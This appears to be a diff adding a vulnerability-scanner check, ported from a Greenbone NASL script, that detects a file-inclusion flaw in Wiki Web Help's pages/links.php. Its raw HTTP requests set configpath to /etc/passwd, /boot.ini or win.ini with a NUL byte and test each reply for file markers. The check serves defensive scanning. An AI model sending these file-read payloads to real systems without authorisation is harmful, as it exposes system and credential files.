@@ -1,0 +1,119 @@
+# Wiki Web Help <= 0.3.11 pages/links.php configpath file inclusion (no CVE)
+#
+# pages/links.php includes the file named by the configpath parameter, so an absolute path to a system file
+# followed by a NUL byte (/etc/passwd%00, /boot.ini%00, /windows/win.ini%00) is read and printed. The same
+# parameter takes a remote URL when allow_url_include is on.
+#
+# Detection (QoD 75, read-only), for each usual folder (web root, /wwh, /wikiwebhelp):
+#   GET <dir>/pages/links.php?configpath=/<file>%00 must come back with a passwd line (root:...:0:0) or the
+#   boot.ini / win.ini section. Control: the same request for a random absent file must carry none of them.
+#   The raw request goes through tcp_connect so the NUL byte reaches the server unchanged. Only a marker name is
+#   recorded, never the file content.
+#
+# Ported from OpenVAS/Greenbone NASL 2012/gb_wwh_55387.nasl (GPL-2.0-only);
+# improvements: a random-absent-file control and several usual folders.
+uid: 8a2f7b3f-c209-4860-97a6-f05fa10cbfe2
+name: "Wiki Web Help links.php configpath file inclusion"
+description: |
+  Wiki Web Help 0.3.11 and earlier include the file named by the configpath parameter of pages/links.php without
+  validation, which lets a remote attacker read local files (and include remote ones when URL includes are
+  enabled).
+
+  This check requests that script under the web root, /wwh and /wikiwebhelp with configpath set to /etc/passwd
+  (then /boot.ini and /windows/win.ini) followed by a NUL byte, and reports the application when the reply carries
+  a passwd line (root:...:0:0) or the boot.ini / win.ini section. The same request for a random absent file must
+  carry none of them. Only a marker name is recorded.
+cves: []
+severity: medium
+cvss: 5.0
+category: file-read
+confidence_base: 0.30
+tags: [wikiwebhelp, php, file-inclusion, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+    loop:
+      over: ["", "/wwh", "/wikiwebhelp"]
+      var: bd
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-bi
+    action: set_var
+    var_name: bi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/pages/links.php?configpath=/{{rnd.name}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: pw
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/pages/links.php?configpath=/etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner) && !ereg("\\[fonts\\]", ctl.banner)'
+    store_as: pw
+
+  - id: bi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/pages/links.php?configpath=/boot.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner) && !ereg("\\[fonts\\]", ctl.banner)'
+    store_as: bi
+
+  - id: wi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/pages/links.php?configpath=/windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner) && !ereg("\\[fonts\\]", ctl.banner)'
+    store_as: wi
+
+  - id: check
+    action: script
+    code: |
+      let a = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let b = if type_of(bi.banner) == "string" { bi.banner } else { "" };
+      let c = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      #{ ok: ereg("root:.*:0:0", a) || ereg("\\[boot loader\\]", b) || ereg("\\[fonts\\]", c) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Wiki Web Help links.php configpath file inclusion"
+        description: "A request for pages/links.php with configpath set to an absolute system file path and a NUL byte returned the file content marker, while the same request for a random absent file did not: local files can be read through the application."
+        remediation: "Update or remove Wiki Web Help; the configpath parameter must never be used to build an include path."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{bd}}/pages/links.php with configpath=/<system file>%00 returned a passwd line (root:...:0:0) or the boot.ini / win.ini section; the random-file control did not"
+      stop: true
